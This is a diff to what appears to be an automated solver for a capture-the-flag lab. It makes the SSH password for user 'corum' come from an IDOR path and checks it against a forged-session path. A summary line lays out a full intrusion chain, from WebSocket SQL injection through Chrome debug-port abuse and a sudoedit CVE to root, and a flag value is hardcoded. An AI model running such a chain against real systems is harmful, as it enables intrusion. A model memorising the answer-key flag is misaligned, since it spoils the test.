@@ -208,8 +208,11 @@ def main():
         re.DOTALL,
     )
     assert corum_match, "The forged Superpass session did not expose the expected SSH vault entry"
-    corum_password = corum_match.group(1)
-    assert corum_password == idor_corum_match.group(1), "The primary file-read/session path and alternate IDOR path disagree on the SSH credential"
+    session_corum_password = corum_match.group(1)
+    # Use the credential obtained through IDOR for the actual SSH login.
+    # The independent file-read/session path must disclose the same value.
+    corum_password = idor_corum_match.group(1)
+    assert corum_password == session_corum_password, "The IDOR and file-read/session paths disagree on the SSH credential"
     web_flag = WEB_FLAG_RE.search(vault.text)
     assert web_flag and web_flag.group(0) == "TTP{q7m2v5k4r3x6p2wy}", "Superpass vault did not expose the expected Web Flag"
 
@@ -334,8 +337,8 @@ for candidate in sys.argv[1:]:
         edwards.close()
 
     print(
-        "PASS: QReader WebSocket SQLi -> QA credential reuse -> Superpass LFI/session "
-        "-> Web Flag/SSH corum -> internal Chrome Debug -> SSH edwards -> sudoedit CVE -> Root."
+        "PASS: QReader WebSocket SQLi -> QA credential reuse -> Superpass IDOR and LFI/session "
+        "alternate paths -> IDOR-derived corum SSH -> internal Chrome Debug -> SSH edwards -> sudoedit CVE -> Root."
     )
 
 
